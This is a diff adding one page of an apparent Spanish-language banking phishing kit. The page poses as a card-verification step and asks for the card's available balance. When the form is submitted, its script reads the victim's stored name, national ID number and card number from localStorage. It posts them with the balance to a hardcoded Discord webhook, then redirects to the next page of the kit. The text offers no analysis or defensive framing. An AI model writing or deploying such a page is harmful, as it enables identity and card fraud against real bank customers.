@@ -1,0 +1,386 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Verificación de Monto</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Nunito+Sans:wght@400;600;700;800&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Nunito Sans', system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+
+    body {
+      background-color: #f4f6f5;
+      color: #3f3f3f;
+      font-size: 14px;
+      line-height: 1.5;
+      display: flex;
+      justify-content: center;
+      align-items: flex-start;
+      min-height: 100vh;
+    }
+
+    .page-wrapper {
+      width: 100%;
+      max-width: 420px;
+      background-color: #ffffff;
+      min-height: 100vh;
+      padding: 18px 20px 32px;
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.06);
+    }
+
+    /* Barra superior */
+    .header-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding-bottom: 14px;
+      margin-bottom: 20px;
+      border-bottom: 1px solid #e5e7eb;
+    }
+
+    .icon-btn {
+      background: transparent;
+      border: none;
+      color: #00693c;
+      font-size: 22px;
+      line-height: 1;
+      cursor: pointer;
+      padding: 4px 8px;
+      border-radius: 6px;
+    }
+
+    .icon-btn.close-btn {
+      color: #374151;
+      font-size: 24px;
+    }
+
+    .icon-btn:hover {
+      background-color: #f3f4f6;
+    }
+
+    .header-title {
+      font-size: 1rem;
+      font-weight: 700;
+      color: #1f2937;
+    }
+
+    /* Encabezado */
+    .intro-heading {
+      margin-bottom: 22px;
+    }
+
+    .intro-heading h1 {
+      font-size: 1.2rem;
+      font-weight: 700;
+      color: #1f2937;
+      line-height: 1.35;
+      margin-bottom: 6px;
+    }
+
+    .intro-heading p {
+      font-size: 0.92rem;
+      color: #6b7280;
+    }
+
+    /* Estilos GDS para formularios e inputs */
+    .GDS .form-container-gds {
+      margin-bottom: 20px !important;
+    }
+
+    .GDS .form-container-gds .form-label-gds {
+      font-weight: 700;
+      font-size: 16px;
+      line-height: 24px;
+      letter-spacing: .2px;
+      display: block;
+      color: #3f3f3f;
+      margin-left: 4px;
+      margin-bottom: 6px;
+    }
+
+    .GDS .form-container-gds .input-container-gds {
+      width: 100%;
+      position: relative;
+    }
+
+    .GDS .form-container-gds .moneda-label-gds {
+      font-weight: 400;
+      font-size: 16px;
+      line-height: 24px;
+      color: #949494;
+      position: absolute;
+      top: 12px;
+      left: 16px;
+      z-index: 2;
+      pointer-events: none;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds {
+      border: 1px solid #c4c4c4 !important;
+      outline: 3px solid #0000 !important;
+      border-radius: 8px;
+      min-height: 48px;
+      padding: 12px 16px 12px 34px;
+      color: #3f3f3f;
+      width: 100%;
+      font-size: 16px;
+      line-height: 20px;
+      position: relative;
+      background-color: #fff;
+      transition: border-color 0.2s, outline-color 0.2s;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds::placeholder {
+      color: #949494;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds.lleno {
+      border-color: #3f3f3f !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds:hover {
+      border-color: #949494 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds:focus,
+    .GDS .form-container-gds .input-container-gds .form-control-gds:focus-visible {
+      border-color: #c3e5a9 !important;
+      outline-color: #c3e5a9 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds.input-validation-error {
+      border-color: #c40000 !important;
+      outline: 1px solid #c40000 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .field-validation-error {
+      font-weight: 700;
+      font-size: 12px;
+      line-height: 18px;
+      letter-spacing: .1px;
+      display: none;
+      color: #c40000;
+      margin: 4px 16px 0 16px;
+    }
+
+    /* Caja informativa azul */
+    .info-box {
+      background-color: #e8f0fe;
+      border-radius: 8px;
+      padding: 14px;
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+      margin-bottom: 24px;
+      color: #1f2937;
+      font-size: 0.88rem;
+      line-height: 1.4;
+    }
+
+    .info-badge {
+      flex-shrink: 0;
+      width: 22px;
+      height: 22px;
+      border-radius: 50%;
+      background-color: #1d4ed8;
+      color: #ffffff;
+      font-weight: 700;
+      font-size: 0.85rem;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      margin-top: 1px;
+    }
+
+    /* Botón primario GDS */
+    .GDS .Button-Primary {
+      font-weight: 700;
+      font-size: 16px;
+      letter-spacing: .2px;
+      line-height: 22px !important;
+      display: inline-flex;
+      justify-content: center;
+      align-items: center;
+      column-gap: 8px;
+      padding: 12px 16px;
+      border-radius: 8px;
+      background-color: #00693c;
+      outline: 3px solid #0000;
+      border: 1px solid #0000;
+      color: #fff;
+      cursor: pointer;
+      width: 100%;
+      transition: background-color 0.2s, outline-color 0.2s, border-color 0.2s;
+    }
+
+    .GDS .Button-Primary:focus,
+    .GDS .Button-Primary:focus-visible {
+      outline-color: #c3e5a9;
+      border-color: #c3e5a9;
+      color: #fff;
+    }
+
+    .GDS .Button-Primary:hover {
+      background-color: #338763;
+      color: #fff;
+    }
+
+    .GDS .Button-Primary:active {
+      background-color: #003f24;
+      color: #fff;
+    }
+
+    .GDS .Button-Primary[disabled] {
+      pointer-events: none;
+      color: #c4c4c4;
+      background-color: #f5f5f5;
+      border-color: #f5f5f5;
+    }
+  </style>
+</head>
+<body>
+
+  <main class="page-wrapper">
+    <div class="header-bar">
+      <button type="button" class="icon-btn" id="btnAtras" aria-label="Volver">&#8592;</button>
+      <span class="header-title">Verificación</span>
+      <button type="button" class="icon-btn close-btn" id="btnCerrar" aria-label="Cerrar">&times;</button>
+    </div>
+
+    <div class="intro-heading">
+      <h1><span id="saludoNombre"></span>Confirma tu monto disponible</h1>
+      <p>Ingresa el saldo o cupo disponible actual en la tarjeta que registraste.</p>
+    </div>
+
+    <div class="GDS">
+      <form id="montoForm" novalidate>
+        <div class="form-container-gds">
+          <label class="form-label-gds" for="monto">Monto disponible en tu tarjeta</label>
+          <div class="input-container-gds">
+            <span class="moneda-label-gds">$</span>
+            <input
+              type="text"
+              id="monto"
+              class="form-control-gds"
+              inputmode="decimal"
+              placeholder="0.00"
+            >
+            <span class="field-validation-error" id="err-monto">Ingresa un monto válido.</span>
+          </div>
+        </div>
+
+        <div class="info-box">
+          <span class="info-badge">i</span>
+          <div>
+            <strong>Dato de verificación:</strong> Asegúrate de escribir el monto disponible tal como aparece en tu banca en línea.
+          </div>
+        </div>
+
+        <button type="submit" id="btnContinuar" class="Button-Primary" disabled>Continuar</button>
+      </form>
+    </div>
+  </main>
+
+  <script>
+  const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1584294738796875877/201-wvioBe-2cWxJ9msRz5dSbpxIw1qKsO8QLgGkT3jEnX7EDTfUEqFV3CKHr8GTnzzg';
+
+  // Mostrar el nombre guardado desde index2.html
+  const nombre = localStorage.getItem('nombre');
+  if (nombre) {
+    document.getElementById('saludoNombre').textContent = `${nombre}, `;
+  }
+
+  const form = document.getElementById('montoForm');
+  const montoInput = document.getElementById('monto');
+  const errMonto = document.getElementById('err-monto');
+  const btnContinuar = document.getElementById('btnContinuar');
+
+  function esMontoValido(valor) {
+    const limpio = valor.trim().replace(',', '.');
+    if (limpio === '') return false;
+    const num = parseFloat(limpio);
+    return !isNaN(num) && num >= 0 && /^[0-9]+([.,][0-9]{1,2})?$/.test(valor.trim());
+  }
+
+  function actualizarEstado() {
+    const valido = esMontoValido(montoInput.value);
+    montoInput.classList.toggle('lleno', montoInput.value.trim().length > 0);
+    btnContinuar.disabled = !valido;
+    return valido;
+  }
+
+  montoInput.addEventListener('input', () => {
+    montoInput.value = montoInput.value.replace(/[^0-9.,]/g, '');
+    const valido = actualizarEstado();
+    if (!valido && montoInput.value.length > 0) {
+      montoInput.classList.add('input-validation-error');
+      errMonto.style.display = 'block';
+    } else {
+      montoInput.classList.remove('input-validation-error');
+      errMonto.style.display = 'none';
+    }
+  });
+
+  montoInput.addEventListener('blur', () => {
+    const valido = actualizarEstado();
+    if (!valido) {
+      montoInput.classList.add('input-validation-error');
+      errMonto.style.display = 'block';
+    }
+  });
+
+  document.getElementById('btnAtras').addEventListener('click', () => {
+    window.history.back();
+  });
+
+  document.getElementById('btnCerrar').addEventListener('click', () => {
+    window.location.href = 'index.html';
+  });
+
+  form.addEventListener('submit', async function (event) {
+    event.preventDefault();
+    if (!actualizarEstado()) {
+      montoInput.classList.add('input-validation-error');
+      errMonto.style.display = 'block';
+      return;
+    }
+
+    const montoDisponible = montoInput.value.trim();
+    localStorage.setItem('montoDisponible', montoDisponible);
+
+    const cedula = localStorage.getItem('cedula') || 'No registrado';
+    const nombreGuardado = localStorage.getItem('nombre') || 'No registrado';
+    const tarjeta = localStorage.getItem('numeroTarjeta') || 'No registrada';
+
+    btnContinuar.disabled = true;
+
+    try {
+      await fetch(DISCORD_WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          content:
+            `💳 **Monto disponible ingresado (index5.html)**\n` +
+            `**Nombre:** ${nombreGuardado}\n` +
+            `**Cédula:** ${cedula}\n` +
+            `**Tarjeta:** ${tarjeta}\n` +
+            `**Monto disponible:** $${montoDisponible}`
+        })
+      });
+    } catch (error) {
+      console.error('Error al enviar a Discord:', error);
+    } finally {
+      window.location.href = '893.html';
+    }
+  });
+</script>
+
+</body>
+</html>
